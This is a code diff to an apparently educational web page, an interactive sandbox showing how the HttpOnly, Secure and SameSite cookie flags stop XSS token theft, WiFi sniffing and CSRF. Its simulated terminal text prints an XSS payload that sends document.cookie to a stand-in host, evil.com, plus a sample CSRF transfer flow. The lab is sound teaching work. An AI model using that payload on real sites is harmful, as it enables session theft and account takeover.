@@ -361,6 +361,38 @@
                 </div>
             </div>
 
+            <!-- GUIDED OBSERVATION BANNER FOR COOKIE LAB -->
+            <div class="p-4 rounded-xl bg-gradient-to-r from-amber-950/40 via-slate-900 to-rose-950/30 border border-amber-500/40 space-y-2">
+                <div class="flex items-center justify-between">
+                    <span class="text-xs font-mono font-bold text-amber-300 uppercase flex items-center gap-1.5">
+                        <span>👀 Observation Guide: How to Use this Security Laboratory</span>
+                    </span>
+                    <span class="px-2 py-0.5 rounded text-[10px] font-mono bg-amber-500/20 text-amber-300 font-bold">
+                        Interactive Attack Sandbox
+                    </span>
+                </div>
+                <div class="grid grid-cols-1 sm:grid-cols-3 gap-2.5 text-xs">
+                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
+                        <div class="text-[10px] font-mono font-bold text-purple-400 uppercase">1. Test HttpOnly (XSS):</div>
+                        <p class="text-slate-300 text-[11px] leading-relaxed">
+                            Click <strong>Test XSS Attack</strong>. While ENABLED, <code>document.cookie</code> evaluates to empty. Toggle to DISABLED and watch the token get hijacked!
+                        </p>
+                    </div>
+                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
+                        <div class="text-[10px] font-mono font-bold text-cyan-400 uppercase">2. Test Secure (WiFi Sniff):</div>
+                        <p class="text-slate-300 text-[11px] leading-relaxed">
+                            Click <strong>Test WiFi Sniffing</strong>. While ENABLED, the browser refuses to send cookies over cleartext HTTP. Toggle to DISABLED to see the token captured in Wireshark.
+                        </p>
+                    </div>
+                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
+                        <div class="text-[10px] font-mono font-bold text-rose-400 uppercase">3. Test SameSite (CSRF):</div>
+                        <p class="text-slate-300 text-[11px] leading-relaxed">
+                            Set <strong>Strict</strong> or <strong>Lax</strong> and click <strong>Test CSRF Link</strong>. Cross-site requests omit cookies. Switch to <strong>None</strong> to see unauthorized transfers succeed!
+                        </p>
+                    </div>
+                </div>
+            </div>
+
             <!-- INTERACTIVE COOKIE BUILDER & ATTACK WORKBENCH -->
             <div class="p-5 rounded-xl bg-slate-950 border border-slate-800 space-y-6">
                 <!-- Top Header -->
@@ -821,29 +853,36 @@
             const badge = document.getElementById('outcome-badge');
             const desc = document.getElementById('outcome-desc');
             const term = document.getElementById('outcome-terminal');
+            const card = document.getElementById('attack-outcome-card');
             term.classList.remove('hidden');
+
+            let isBlocked = false;
 
             if (attackType === 'xss') {
                 title.textContent = 'Attack Test: Cross-Site Scripting (XSS) Token Theft';
                 if (cookieConfig.httpOnly) {
+                    isBlocked = true;
                     badge.textContent = 'ATTACK BLOCKED (HttpOnly Active)';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
                     desc.innerHTML = '<strong class="text-emerald-400">🛡️ Defense Succeeded!</strong> The injected malicious JavaScript tried to access <code>document.cookie</code> to steal the session token. Because <code>HttpOnly</code> is enabled, the browser completely hid the cookie from JavaScript execution context. The token remains safe!';
-                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)</script>\n> Browser Console: document.cookie evaluated to "" (Hidden by HttpOnly directive)\n> HTTP Exfiltration Payload sent: https://evil.com/steal?c=\n> Result: Attacker received EMPTY cookie string. Account secure!`;
+                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)<\\/script>\n> Browser Console: document.cookie evaluated to "" (Hidden by HttpOnly directive)\n> HTTP Exfiltration Payload sent: https://evil.com/steal?c=\n> Result: Attacker received EMPTY cookie string. Account secure!`;
                 } else {
+                    isBlocked = false;
                     badge.textContent = 'CRITICAL BREACH! TOKEN STOLEN';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
                     desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> Because <code>HttpOnly</code> was DISABLED, the injected script successfully read the cookie through <code>document.cookie</code> and transmitted it directly to the attacker\'s command-and-control server!';
-                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)</script>\n> Browser Console: document.cookie evaluated to "session=sess_98fa21ca"\n> Exfiltration Sent: https://evil.com/steal?c=session=sess_98fa21ca\n> [!] Attacker hijacked user account!`;
+                    term.textContent = `> Injected Payload: <script>fetch('https://evil.com/steal?c=' + document.cookie)<\\/script>\n> Browser Console: document.cookie evaluated to "session=sess_98fa21ca"\n> Exfiltration Sent: https://evil.com/steal?c=session=sess_98fa21ca\n> [!] Attacker hijacked user account!`;
                 }
             } else if (attackType === 'sniff') {
                 title.textContent = 'Attack Test: Public WiFi Cleartext Sniffing (Wireshark)';
                 if (cookieConfig.secure) {
+                    isBlocked = true;
                     badge.textContent = 'ATTACK BLOCKED (Secure Flag Active)';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
                     desc.innerHTML = '<strong class="text-emerald-400">🛡️ Defense Succeeded!</strong> The victim connected to an unencrypted <code>http://</code> URL on a public cafe WiFi. Because the cookie has the <code>Secure</code> flag, the browser strictly withheld the cookie and refused to transmit it over cleartext!';
                     term.textContent = `> Client requested: http://portal.site.com/profile (Insecure HTTP)\n> Browser Policy Check: Cookie has Secure=true\n> Browser Action: Cookie OMITTED from plain HTTP request\n> Packet Sniffer: Captured plain HTTP GET /profile without any Cookie header!\n> Result: Session token never exposed over WiFi airwaves.`;
                 } else {
+                    isBlocked = false;
                     badge.textContent = 'TOKEN SNIFFED IN CLEARTEXT';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
                     desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> Because the <code>Secure</code> flag was MISSING, the browser sent the cookie in plain ASCII over cleartext HTTP. Anyone running Wireshark on the same coffee shop network intercepted your session!';
@@ -852,21 +891,32 @@
             } else if (attackType === 'csrf') {
                 title.textContent = 'Attack Test: Cross-Site Request Forgery (CSRF Phishing Site)';
                 if (cookieConfig.sameSite === 'Strict') {
+                    isBlocked = true;
                     badge.textContent = 'CSRF BLOCKED (SameSite=Strict)';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
                     desc.innerHTML = '<strong class="text-emerald-400">🛡️ Maximum CSRF Protection!</strong> The user visited <code>evil-phishing.com</code> which submitted a hidden cross-site POST form to transfer money. Because <code>SameSite=Strict</code> is enabled, the browser strictly blocked the session cookie from traveling cross-site!';
                     term.textContent = `> Phishing Site: evil-phishing.com dispatched POST to portal.site.com/transfer\n> Origin Check: evil-phishing.com != portal.site.com (Cross-Site)\n> SameSite Directive: Strict\n> Browser Action: Cookie OMITTED completely\n> Server Response: 401 Unauthorized (No session token attached. Transfer failed!)`;
                 } else if (cookieConfig.sameSite === 'Lax') {
+                    isBlocked = true;
                     badge.textContent = 'CSRF POST BLOCKED (SameSite=Lax)';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-emerald-500/20 text-emerald-300 border border-emerald-500/30 font-bold';
                     desc.innerHTML = '<strong class="text-emerald-400">🛡️ Modern Default Protection!</strong> <code>SameSite=Lax</code> permits cookies when users click a regular top-level link (GET), but strictly strips cookies on cross-site form submissions (POST) and AJAX requests. The unauthorized transfer was prevented!';
                     term.textContent = `> Phishing Site: evil-phishing.com submitted cross-site POST form\n> SameSite Directive: Lax\n> Rule: Cross-site POST requests do NOT receive Lax cookies\n> Browser Action: Cookie OMITTED\n> Server Response: 401 Unauthorized (Transfer rejected!)`;
                 } else {
+                    isBlocked = false;
                     badge.textContent = 'CSRF SUCCEEDED! (SameSite=None)';
                     badge.className = 'px-2 py-0.5 rounded text-[10px] font-mono bg-rose-500/20 text-rose-300 border border-rose-500/30 font-bold animate-pulse';
                     desc.innerHTML = '<strong class="text-rose-400">🚨 Vulnerability Exploited!</strong> With <code>SameSite=None</code>, the browser attached your authentication cookie to the cross-site request originating from the hacker\'s website! The server trusted the request and executed the unauthorized transfer!';
                     term.textContent = `> Phishing Site: evil-phishing.com submitted cross-site POST form\n> SameSite Directive: None\n> Browser Action: Attached Cookie: session=sess_98fa21ca\n> Server Backend: Valid session recognized -> Transferred $5,000 to Attacker!\n> [!] CSRF attack fully succeeded.`;
                 }
+            }
+
+            // Animate card outline flash
+            if (card) {
+                card.className = `p-4 rounded-xl bg-slate-900 border ${isBlocked ? 'border-emerald-400 ring-2 ring-emerald-500/40' : 'border-rose-400 ring-2 ring-rose-500/40'} space-y-2 transition-all duration-300`;
+                setTimeout(() => {
+                    card.className = 'p-4 rounded-xl bg-slate-900 border border-slate-800 space-y-2 transition-all duration-500';
+                }, 800);
             }
         };
 
